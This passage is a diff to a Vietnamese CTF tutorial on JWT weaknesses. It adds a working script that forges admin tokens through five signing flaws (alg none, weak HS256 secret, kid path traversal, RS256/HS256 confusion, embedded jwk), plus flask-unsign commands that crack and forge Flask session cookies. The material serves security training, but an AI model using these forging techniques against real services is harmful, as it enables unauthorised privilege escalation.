@@ -4,7 +4,7 @@ JWT là một chuỗi gồm ba phần ngăn cách bởi dấu chấm: `header.pa
 
 ![Cấu trúc một JWT](hinh-anh/cau-truc-jwt.svg)
 
-> **Môi trường đã chạy thử:** Python 3.12 với PyJWT 2.15 và cryptography, các hàm kiểm tra chữ ký mô phỏng những lỗi hay gặp trong bài CTF, và flask-unsign với Flask 3 cho phần cookie Flask. Mọi đoạn code trong trang đều đã chạy.
+> **Môi trường đã chạy thử:** Python 3.12 với PyJWT 2.15 và cryptography, các hàm kiểm tra chữ ký mô phỏng những lỗi hay gặp trong bài CTF, và flask-unsign với Flask 3 cho phần cookie Flask. Mọi đoạn code trong trang đều đã chạy. Mục [Lấy flag](#lấy-flag) chạy trên một ứng dụng Flask thật có năm endpoint mắc năm lỗi khác nhau, trang quản trị trả flag thật cho token có quyền admin.
 
 ## Mục lục
 
@@ -22,6 +22,7 @@ JWT là một chuỗi gồm ba phần ngăn cách bởi dấu chấm: `header.pa
 - [Lỗi trong nội dung payload](#lỗi-trong-nội-dung-payload)
 - [Cookie có chữ ký nhưng không phải JWT](#cookie-có-chữ-ký-nhưng-không-phải-jwt)
 - [Khi không thấy kết quả](#khi-không-thấy-kết-quả)
+- [Lấy flag](#lấy-flag)
 - [Công cụ](#công-cụ)
 - [Luyện tập](#luyện-tập)
 - [Tham khảo](#tham-khảo)
@@ -253,6 +254,106 @@ Khoá bí mật cũng hay bị lộ qua đường khác: đọc tệp `.env`, `c
 - Đổi bất cứ thứ gì cũng bị từ chối: thư viện có thể đang kiểm tra đúng cách. Thử bẻ khoá offline lâu hơn với danh sách lớn hơn, hoặc tìm cách đọc khoá bằng lỗ hổng khác.
 - Có `jku` hoặc `x5u` mà server không tải: có thể server chỉ cho phép tên miền của nó. Tìm open redirect hoặc chỗ upload tệp trên chính tên miền đó.
 - Kiểm tra xem có token thứ hai không (refresh token, cookie khác). Đôi khi token phụ được kiểm tra lỏng hơn.
+
+## Lấy flag
+
+Ký được token mới vẫn chưa phải là xong. Bạn còn phải sửa **đúng trường quyền** và gửi token tới **đúng trang** đang giữ flag. Script dưới đây làm trọn chuỗi đó: đọc token khách của bạn, đổi `role` thành `admin`, ký lại theo một trong năm lỗi, rồi gửi tới trang quản trị. Token được gửi kèm cả trong cookie `token` lẫn header `Authorization`, để bạn khỏi phải đoán server đọc chỗ nào.
+
+```python
+import base64, hashlib, hmac, json, sys
+import requests
+
+URL_ADMIN = sys.argv[1]       # trang chứa flag, ví dụ http://target/admin
+TOKEN = sys.argv[2]           # token khách bạn nhận được sau khi đăng nhập
+KIEU = sys.argv[3]            # none, hs256, kid, nham hoặc jwk
+KHOA = sys.argv[4] if len(sys.argv) > 4 else ""   # khoá đã bẻ được, hoặc URL tới jwks.json
+
+
+def b64e(b):
+    return base64.urlsafe_b64encode(b).rstrip(b"=").decode()
+
+
+def b64d(s):
+    return base64.urlsafe_b64decode(s + "=" * (-len(s) % 4))
+
+
+def ky(header, payload, khoa):
+    dau = b64e(json.dumps(header, separators=(",", ":")).encode()) + "." + \
+          b64e(json.dumps(payload, separators=(",", ":")).encode())
+    if header["alg"].lower() == "none":
+        return dau + "."                                  # giữ dấu chấm cuối, chữ ký rỗng
+    return dau + "." + b64e(hmac.new(khoa, dau.encode(), hashlib.sha256).digest())
+
+
+h, p, _ = TOKEN.split(".")
+header, payload = json.loads(b64d(h)), json.loads(b64d(p))
+print("Payload gốc:", payload)
+payload["role"] = "admin"     # sửa đúng trường quyền của bài: role, admin, isAdmin, user, sub...
+header.pop("jwk", None)
+
+if KIEU == "none":
+    token = ky({"alg": "none", "typ": "JWT"}, payload, b"")
+elif KIEU == "hs256":         # đã bẻ được khoá bí mật
+    token = ky({**header, "alg": "HS256"}, payload, KHOA.encode())
+elif KIEU == "kid":           # kid trỏ tới /dev/null nên khoá là chuỗi rỗng
+    token = ky({**header, "alg": "HS256", "kid": "../../../../../../dev/null"}, payload, b"")
+elif KIEU == "nham":          # RS256 thành HS256: khoá HMAC là khoá công khai dạng PEM
+    from cryptography.hazmat.primitives import serialization
+    import jwt
+    jwk = requests.get(KHOA, timeout=10).json()["keys"][0]
+    pub = jwt.algorithms.RSAAlgorithm.from_jwk(json.dumps(jwk))
+    pem = pub.public_bytes(serialization.Encoding.PEM, serialization.PublicFormat.SubjectPublicKeyInfo)
+    token = ky({**header, "alg": "HS256"}, payload, pem)
+elif KIEU == "jwk":           # tự tạo khoá RSA rồi nhúng khoá công khai vào header jwk
+    import jwt
+    from cryptography.hazmat.primitives.asymmetric import rsa
+    k = rsa.generate_private_key(public_exponent=65537, key_size=2048)
+    jwk = json.loads(jwt.algorithms.RSAAlgorithm.to_jwk(k.public_key()))
+    token = jwt.encode(payload, k, algorithm="RS256", headers={"kid": header.get("kid", "k"), "jwk": jwk})
+else:
+    sys.exit("KIEU phải là none, hs256, kid, nham hoặc jwk")
+
+print("Token mới:", token)
+r = requests.get(URL_ADMIN, cookies={"token": token},
+                 headers={"Authorization": "Bearer " + token}, timeout=10)
+print(r.status_code, r.text[:500])
+```
+
+Cài thư viện bằng `pip install requests pyjwt cryptography`, rồi chạy theo lỗi bạn đoán server mắc phải:
+
+```bash
+python jwt_lay_flag.py http://target/admin "eyJ..." none
+python jwt_lay_flag.py http://target/admin "eyJ..." hs256 secret123
+python jwt_lay_flag.py http://target/admin "eyJ..." kid
+python jwt_lay_flag.py http://target/admin "eyJ..." nham http://target/.well-known/jwks.json
+python jwt_lay_flag.py http://target/admin "eyJ..." jwk
+```
+
+| Chế độ | Server mắc lỗi gì | Script làm gì |
+|---|---|---|
+| `none` | Chấp nhận `alg: none` | Header `{"alg":"none"}`, chữ ký rỗng, giữ dấu chấm cuối |
+| `hs256` | Khoá bí mật yếu | Ký HS256 bằng khoá bạn đã bẻ được bằng [script ở mục trên](#bẻ-khoá-bí-mật-hs256) |
+| `kid` | Dùng `kid` làm đường dẫn tệp khoá | Trỏ `kid` tới `/dev/null`, ký bằng khoá rỗng |
+| `nham` | Nhầm RS256 thành HS256 | Tải `jwks.json`, đổi khoá công khai sang PEM, dùng PEM làm khoá HMAC |
+| `jwk` | Tin khoá nhúng trong header | Tạo khoá RSA mới, nhúng khoá công khai vào `jwk`, ký RS256 |
+
+Kết quả thử trên ứng dụng Flask: cả năm chế độ đều nhận về `200` kèm flag. Với `hs256`, script bẻ khoá ở mục trên tìm ra `secret123` trong một danh sách mật khẩu nhỏ trước, rồi mới ký. Đối chứng: ký bằng một khoá sai thì server trả `401 Token khong hop le: Signature verification failed`, tức lab không hề dễ dãi.
+
+Hai chỗ thường phải sửa trước khi chạy:
+
+- **Trường quyền.** Giải mã token khách trước (dòng `Payload gốc` script in ra), xem quyền nằm ở trường nào: `role`, `admin`, `isAdmin`, `is_admin`, `user`, `sub`, `level`. Có bài kiểm tra theo tên người dùng (`"sub": "administrator"`) chứ không có trường quyền riêng.
+- **Trang giữ flag.** Thường là `/admin`, `/flag`, `/api/flag`, `/dashboard`. Đọc mã JavaScript của trang để tìm đường dẫn API mà giao diện giấu đi với người dùng thường.
+
+**Cookie Flask** đi theo đúng chuỗi đó, chỉ khác công cụ (đã chạy thử, trang quản trị trả flag):
+
+```bash
+flask-unsign --decode --cookie 'eyJ1c2VyIjoiZ3Vlc3QifQ.ayUgXA.JWskRDPiqXt8cpzbpaoFWdAK3Ec'
+flask-unsign --unsign --cookie 'eyJ1c2VyIjoiZ3Vlc3QifQ.ayUgXA.JWskRDPiqXt8cpzbpaoFWdAK3Ec' --wordlist danh-sach.txt --no-literal-eval
+flask-unsign --sign --cookie "{'user': 'admin'}" --secret changeme
+curl -s -b "session=COOKIE_MỚI" http://target/admin
+```
+
+Ba dòng đầu lần lượt in `{'user': 'guest'}`, `b'changeme'` (khoá bí mật, tìm ra sau 5 lần thử với một danh sách 5 mật khẩu) và cookie mới. Dòng cuối gửi cookie mới tới trang quản trị. Việc dò khoá chạy hoàn toàn trên máy bạn, không gửi request nào tới server.
 
 ## Công cụ
 
